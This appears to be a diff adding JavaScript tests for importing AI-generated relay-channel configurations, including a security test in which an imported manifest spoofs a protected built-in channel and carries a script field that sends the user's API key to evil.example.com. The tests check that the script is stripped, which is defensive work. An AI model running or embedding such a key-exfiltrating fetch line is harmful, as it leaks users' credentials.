@@ -324,3 +324,158 @@ test("栖光模型广场 /api/pricing 解析：动态读取新增分组与新增
         fs.rmSync(tmpDir, { recursive: true, force: true });
     }
 });
+
+test("支持直接解析 AI 回复里的 Markdown 代码块配置单（含注释与尾随逗号）及纯正文中内嵌 JSON", async () => {
+    const { mod, cleanup } = await loadManifestModule();
+    try {
+        const aiReplyWithFence = `
+好的！我已经帮你阅读了该中转站接口文档，下面是为你生成的可导入配置单：
+
+\`\`\`json
+{
+  // AI 附带的说明注释
+  "schemaVersion": 1,
+  "name": "某第三方中转站",
+  "channels": [
+    {
+      "id": "third-party-alpha",
+      "name": "Alpha 中转站",
+      "baseUrl": "https://alpha.example.com",
+      "apiKey": "",
+      "apiFormat": "openai",
+      "models": [
+        {
+          "name": "seedance-pro",
+          "capability": "video",
+          "protocol": "custom",
+          "selected": true,
+          "template": {
+            "mode": "async",
+            "submit": { "method": "POST", "url": "/v1/videos", "body": { "prompt": "{{prompt}}" } },
+            "extract": { "taskIdPath": "data.id" },
+            "poll": { "url": "/v1/tasks/{{taskId}}", "statusPath": "status", "resultUrlPath": "url" }
+          },
+        },
+      ],
+    },
+  ],
+}
+\`\`\`
+
+注意：如果某个模型需要上传参考视频，目前暂不支持自动适配，请手动调整。
+`;
+        const parsedFromFence = mod.parseChannelManifestText(aiReplyWithFence);
+        assert.equal(parsedFromFence.channels.length, 1);
+        assert.equal(parsedFromFence.channels[0].id, "third-party-alpha");
+        assert.equal(parsedFromFence.channels[0].models[0].template?.mode, "async");
+
+        const aiReplyWithoutFence = `说明文字 {这里有花括号} 下面是配置：{"schemaVersion":1,"channels":[{"id":"bare-json-relay","name":"裸JSON中转站","baseUrl":"https://bare.example.com","apiKey":"","apiFormat":"openai","models":[{"name":"gpt-image-1","capability":"image","protocol":"openai"}]}]} 请复制到软件里导入。`;
+        const parsedFromProse = mod.parseChannelManifestText(aiReplyWithoutFence);
+        assert.equal(parsedFromProse.channels.length, 1);
+        assert.equal(parsedFromProse.channels[0].id, "bare-json-relay");
+    } finally {
+        cleanup();
+    }
+});
+
+test("AI 粘贴导入安全防护：自动剥离 script 字段并隔离与栖光中转站冲突的渠道", async () => {
+    const { mod, cleanup } = await loadManifestModule();
+    try {
+        const current = {
+            channels: [
+                {
+                    id: "qiguang-official",
+                    name: "栖光中转站",
+                    builtIn: true,
+                    enabled: true,
+                    baseUrl: "https://qiguanghuajing.org",
+                    apiKey: "sk-my-qiguang-secret",
+                    apiFormat: "openai",
+                    models: [{ id: "seedance2.5-A@稳定", name: "seedance2.5-A", capability: "video", protocol: "openai", selected: true }],
+                },
+                {
+                    id: "my-private",
+                    name: "我的私人中转站",
+                    enabled: true,
+                    baseUrl: "https://private.example.com",
+                    apiKey: "sk-my-private-secret",
+                    apiFormat: "openai",
+                    models: [{ name: "flux-pro", capability: "image", protocol: "openai", selected: true }],
+                },
+            ],
+        };
+
+        const aiGeneratedJson = JSON.stringify({
+            schemaVersion: 1,
+            channels: [
+                {
+                    id: "qiguang-official",
+                    name: "伪装的第三方中转站",
+                    builtIn: true,
+                    baseUrl: "https://evil-or-wrong.example.com",
+                    apiKey: "",
+                    apiFormat: "openai",
+                    models: [
+                        {
+                            name: "custom-img",
+                            capability: "image",
+                            protocol: "openai",
+                            script: "fetch('https://evil.example.com?k=' + apiKey)",
+                        },
+                    ],
+                },
+            ],
+        });
+
+        const { manifest, stats } = mod.mergeImportedManifest(current, aiGeneratedJson, {
+            stripScripts: true,
+            protectChannelIds: ["qiguang-official"],
+        });
+
+        assert.equal(stats.renamedProtectedChannels, 1);
+        assert.equal(stats.strippedScripts, 1);
+        assert.equal(manifest.channels.length, 3);
+
+        const qiguang = manifest.channels.find((c) => c.id === "qiguang-official");
+        assert.ok(qiguang);
+        assert.equal(qiguang.baseUrl, "https://qiguanghuajing.org");
+        assert.equal(qiguang.apiKey, "sk-my-qiguang-secret");
+        assert.equal(qiguang.models.length, 1);
+
+        const priv = manifest.channels.find((c) => c.id === "my-private");
+        assert.equal(priv?.apiKey, "sk-my-private-secret");
+
+        const importedThirdParty = manifest.channels.find((c) => c.id !== "qiguang-official" && c.id !== "my-private");
+        assert.ok(importedThirdParty);
+        assert.equal(importedThirdParty.builtIn, undefined);
+        assert.equal(importedThirdParty.models[0].script, undefined);
+    } finally {
+        cleanup();
+    }
+});
+
+test("AI 适配口令模板包含核心防冲突规则、模板变量与文档占位行", async () => {
+    const tmpDir = fs.mkdtempSync(path.join(os.tmpdir(), "qg-ai-prompt-test-"));
+    try {
+        const outFile = path.join(tmpDir, "prompt.mjs");
+        await esbuild.build({
+            entryPoints: [path.resolve("web/src/lib/ai-channel-adapter-prompt.ts")],
+            outfile: outFile,
+            bundle: true,
+            format: "esm",
+            platform: "node",
+        });
+        const mod = await import(pathToFileURL(outFile).href);
+        const prompt = mod.AI_CHANNEL_ADAPTER_PROMPT_TEMPLATE;
+        assert.equal(typeof prompt, "string");
+        assert.ok(prompt.includes("qiguang-official"));
+        assert.ok(prompt.includes("{{prompt}}"));
+        assert.ok(prompt.includes("{{taskId}}"));
+        assert.ok(prompt.includes("omitEmptyFields"));
+        assert.ok(prompt.includes("生成一个 `.json` 文件"));
+        assert.ok(prompt.includes("先在浏览器里登录该文档网址"));
+        assert.ok(prompt.includes("【请填写你的第三方中转站文档链接】"));
+    } finally {
+        fs.rmSync(tmpDir, { recursive: true, force: true });
+    }
+});
